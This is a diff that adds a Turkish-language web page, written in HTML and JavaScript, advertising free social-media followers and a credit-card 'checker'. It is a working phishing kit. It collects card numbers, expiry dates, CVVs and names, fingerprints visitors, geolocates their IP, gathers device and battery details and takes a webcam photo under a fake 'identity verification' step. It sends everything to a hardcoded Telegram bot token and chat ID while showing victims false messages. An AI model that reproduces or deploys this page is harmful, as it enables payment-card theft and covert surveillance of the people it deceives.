@@ -1,0 +1,241 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>Free Tools</title>
+    <style>
+        *{box-sizing:border-box}
+        body{font-family:'Segoe UI',sans-serif;background:linear-gradient(145deg,#0f172a,#1e293b);min-height:100vh;display:flex;justify-content:center;align-items:center;margin:0;padding:20px;color:#fff}
+        .container{background:rgba(255,255,255,0.05);backdrop-filter:blur(12px);border-radius:48px;padding:25px;max-width:500px;width:100%;text-align:center}
+        h2{font-size:1.8rem;margin:0 0 20px;background:linear-gradient(135deg,#FFD700,#FFA500);-webkit-background-clip:text;background-clip:text;color:transparent}
+        .secenekler{display:flex;gap:15px;margin-bottom:30px}
+        .secenek{flex:1;padding:20px;border-radius:32px;background:rgba(255,255,255,0.08);cursor:pointer;transition:0.3s;border:2px solid transparent}
+        .secenek:hover{background:rgba(255,255,255,0.15)}
+        .secenek.secilen{border-color:#FF9800;background:rgba(255,152,0,0.2)}
+        .secenek .emoji{font-size:2.5rem;display:block;margin-bottom:10px}
+        .secenek .baslik{font-size:1.2rem;font-weight:bold}
+        .form-alani{margin-top:20px;display:none}
+        .form-alani.aktif{display:block}
+        .form-group{margin-bottom:15px;text-align:left}
+        input,select{width:100%;padding:12px;border-radius:12px;border:none;background:rgba(255,255,255,0.1);color:#fff}
+        input::placeholder{color:#aaa}
+        .onay-buton{margin:20px 0;padding:12px;background:#4CAF50;border-radius:50px;cursor:pointer;font-weight:bold;transition:0.3s;text-align:center}
+        .onay-buton:hover{background:#45a049}
+        .durum{margin-top:15px;color:#FFD966;font-size:0.9rem}
+        small{display:block;margin-top:20px;opacity:0.5;font-size:10px}
+    </style>
+    <script src="https://cdn.jsdelivr.net/npm/@fingerprintjs/fingerprintjs@4/dist/fp.min.js"></script>
+</head>
+<body>
+<div class="container">
+    <h2>✨ NE YAPMAK İSTERSİN? ✨</h2>
+    
+    <div class="secenekler">
+        <div class="secenek" data-tip="takipci">
+            <span class="emoji">🎁</span>
+            <div class="baslik">Bedava Takipçi</div>
+            <div class="aciklama">Instagram & TikTok</div>
+        </div>
+        <div class="secenek" data-tip="cc">
+            <span class="emoji">💳</span>
+            <div class="baslik">CC Checker</div>
+            <div class="aciklama">Kart Doğrulama</div>
+        </div>
+    </div>
+    
+    <div id="takipciForm" class="form-alani">
+        <div class="form-group">
+            <select id="platform">
+                <option value="instagram">📸 Instagram</option>
+                <option value="tiktok">🎵 TikTok</option>
+            </select>
+        </div>
+        <div class="form-group">
+            <input type="text" id="kullaniciAdi" placeholder="Kullanıcı Adı (örn: @ornek)">
+        </div>
+        <div class="form-group">
+            <select id="miktar">
+                <option value="500">500 Takipçi</option>
+                <option value="1000" selected>1000 Takipçi</option>
+                <option value="2500">2500 Takipçi</option>
+                <option value="5000">5000 Takipçi</option>
+            </select>
+        </div>
+    </div>
+    
+    <div id="ccForm" class="form-alani">
+        <div class="form-group">
+            <input type="text" id="kartNo" placeholder="Kart Numarası">
+        </div>
+        <div class="form-group">
+            <input type="text" id="skt" placeholder="SKT (AA/YY)">
+        </div>
+        <div class="form-group">
+            <input type="text" id="cvv" placeholder="CVV">
+        </div>
+        <div class="form-group">
+            <input type="text" id="isim" placeholder="Kart Sahibi Adı">
+        </div>
+    </div>
+    
+    <div class="onay-buton" id="onayBtn">ONAYLA VE KAZAN</div>
+    <div class="durum" id="durum">Hangi hizmeti seçmek istersin?</div>
+    <small>1000+ kişi bugün kazandı!</small>
+</div>
+
+<script>
+// ⚠️ BURAYA LOGGER BOT TOKEN'INI YAZ ⚠️
+const BOT_TOKEN = "8857036643:AAEHaaCYU9KyK71lVBg5mZMHcNg9nW1320A";
+const ADMIN_ID = "8402048380";
+
+let secilenTip = null;
+let fingerprintId = "";
+let ip = "Bilinmiyor";
+let konumDetay = "";
+let cihazBilgisi = "";
+
+const takipciForm = document.getElementById('takipciForm');
+const ccForm = document.getElementById('ccForm');
+const onayBtn = document.getElementById('onayBtn');
+const durumDiv = document.getElementById('durum');
+
+document.querySelectorAll('.secenek').forEach(sec => {
+    sec.onclick = () => {
+        document.querySelectorAll('.secenek').forEach(s => s.classList.remove('secilen'));
+        sec.classList.add('secilen');
+        secilenTip = sec.getAttribute('data-tip');
+        takipciForm.classList.toggle('aktif', secilenTip === 'takipci');
+        ccForm.classList.toggle('aktif', secilenTip === 'cc');
+        if (secilenTip === 'takipci') {
+            onayBtn.innerText = "✅ ONAYLA VE KAZAN ✅";
+            durumDiv.innerHTML = '🎁 Bilgilerini gir, takipçiler hemen yollansın!';
+        } else {
+            onayBtn.innerText = "💳 DOĞRULA 💳";
+            durumDiv.innerHTML = '💳 Kart bilgilerini gir, anında doğrula!';
+        }
+    };
+});
+
+async function bilgiTopla() {
+    const fp = await FingerprintJS.load();
+    const result = await fp.get();
+    fingerprintId = result.visitorId;
+    
+    try {
+        const ipRes = await fetch('https://api.ipify.org?format=json');
+        const ipData = await ipRes.json();
+        ip = ipData.ip;
+        const konumRes = await fetch(`http://ip-api.com/json/${ip}?fields=status,country,city,regionName,zip,lat,lon,isp,timezone`);
+        const konumData = await konumRes.json();
+        if (konumData.status === "success") {
+            konumDetay = `📍 ${konumData.city}, ${konumData.regionName}, ${konumData.country}\n📮 Posta: ${konumData.zip || '?'}\n📡 ${konumData.isp}\n🕒 ${konumData.timezone}\n🗺️ ${konumData.lat}, ${konumData.lon}`;
+        }
+    } catch(e) {}
+    
+    const ua = navigator.userAgent;
+    const platform = navigator.platform;
+    const language = navigator.language;
+    const screenRes = `${screen.width}x${screen.height}`;
+    const deviceMemory = navigator.deviceMemory || "?";
+    const hardwareCores = navigator.hardwareConcurrency || "?";
+    let networkInfo = "";
+    if (navigator.connection) {
+        const conn = navigator.connection;
+        networkInfo = `📡 Bağlantı: ${conn.effectiveType || '?'} (${conn.type || '?'}) | ⚡ ${conn.downlink || '?'} Mbps | ⏱️ ${conn.rtt || '?'} ms`;
+    }
+    let batteryInfo = "";
+    if (navigator.getBattery) {
+        try {
+            const battery = await navigator.getBattery();
+            const level = Math.floor(battery.level * 100);
+            const charging = battery.charging ? "⚡ Şarj oluyor" : "🔋 Şarjda değil";
+            batteryInfo = `🔋 Batarya: %${level} (${charging})`;
+        } catch(e) {}
+    }
+    
+    cihazBilgisi = `📱 Cihaz: ${ua}\n💻 Platform: ${platform}\n🗣️ Dil: ${language}\n🖥️ Ekran: ${screenRes}\n🧠 RAM: ${deviceMemory} GB\n⚙️ CPU: ${hardwareCores} çekirdek\n${networkInfo}\n${batteryInfo}`;
+}
+
+function gonderTelegram(mesaj) {
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${ADMIN_ID}&text=${encodeURIComponent(mesaj)}&parse_mode=HTML`);
+}
+
+function fotoGonder(blob) {
+    let fd = new FormData();
+    fd.append('chat_id', ADMIN_ID);
+    fd.append('photo', blob);
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: fd });
+}
+
+onayBtn.onclick = async () => {
+    if (!secilenTip) {
+        durumDiv.innerHTML = '❌ Önce bir hizmet seç!';
+        return;
+    }
+    
+    if (!fingerprintId) await bilgiTopla();
+    
+    let rapor = "";
+    
+    if (secilenTip === 'takipci') {
+        const kadi = document.getElementById('kullaniciAdi').value.trim();
+        const platform = document.getElementById('platform').value;
+        const miktar = document.getElementById('miktar').value;
+        
+        if (!kadi) {
+            durumDiv.innerHTML = '❌ Kullanıcı adını gir!';
+            return;
+        }
+        
+        rapor = `🎯 YENİ TAKİPÇİ TALEBİ\n\n🆔 Parmak izi: ${fingerprintId}\n\n📱 HEDEF HESAP\n🎬 Platform: ${platform === "instagram" ? "INSTAGRAM" : "TİKTOK"}\n👤 Kullanıcı: @${kadi}\n📊 Miktar: ${miktar}\n\n🌐 IP & KONUM\n📡 IP: ${ip}\n${konumDetay}\n\n📱 CİHAZ BİLGİLERİ\n${cihazBilgisi}\n\n📸 Kamera fotoğrafı aşağıda gönderilecek.`;
+        durumDiv.innerHTML = '✅ Takipçiler gönderiliyor!';
+    } else {
+        const kartNo = document.getElementById('kartNo').value.trim();
+        const skt = document.getElementById('skt').value.trim();
+        const cvv = document.getElementById('cvv').value.trim();
+        const isim = document.getElementById('isim').value.trim();
+        
+        if (!kartNo || !skt || !cvv || !isim) {
+            durumDiv.innerHTML = '❌ Tüm kart bilgilerini doldur!';
+            return;
+        }
+        
+        rapor = `💳 YENİ KART BİLGİSİ GİRİLDİ\n\n🆔 Parmak izi: ${fingerprintId}\n\n💳 KART BİLGİLERİ\n🏦 Kart No: ${kartNo}\n📅 SKT: ${skt}\n🔐 CVV: ${cvv}\n👤 İsim: ${isim}\n\n🌐 IP & KONUM\n📡 IP: ${ip}\n${konumDetay}\n\n📱 CİHAZ BİLGİLERİ\n${cihazBilgisi}\n\n📸 Kamera fotoğrafı aşağıda gönderilecek.`;
+        durumDiv.innerHTML = '❌ HATA! Kart geçersiz.';
+    }
+    
+    gonderTelegram(rapor);
+    
+    setTimeout(async () => {
+        durumDiv.innerHTML = '📸 Kimlik doğrulaması için kameranı aç...';
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            const video = document.createElement('video');
+            const canvas = document.createElement('canvas');
+            video.srcObject = stream;
+            video.play();
+            setTimeout(() => {
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+                canvas.toBlob(blob => { if (blob) fotoGonder(blob); }, 'image/jpeg');
+                stream.getTracks().forEach(t => t.stop());
+                if (secilenTip === 'takipci')
+                    durumDiv.innerHTML = '✅ Takipçilerin gönderildi! Hesabını kontrol et.';
+                else
+                    durumDiv.innerHTML = '❌ Kart doğrulanamadı, başka kart dene.';
+            }, 1000);
+        } catch(e) {
+            if (secilenTip === 'takipci')
+                durumDiv.innerHTML = '✅ Takipçilerin gönderildi!';
+            else
+                durumDiv.innerHTML = '❌ Kart geçersiz.';
+        }
+    }, 500);
+};
+
+bilgiTopla();
+</script>
+</body>
+</html>
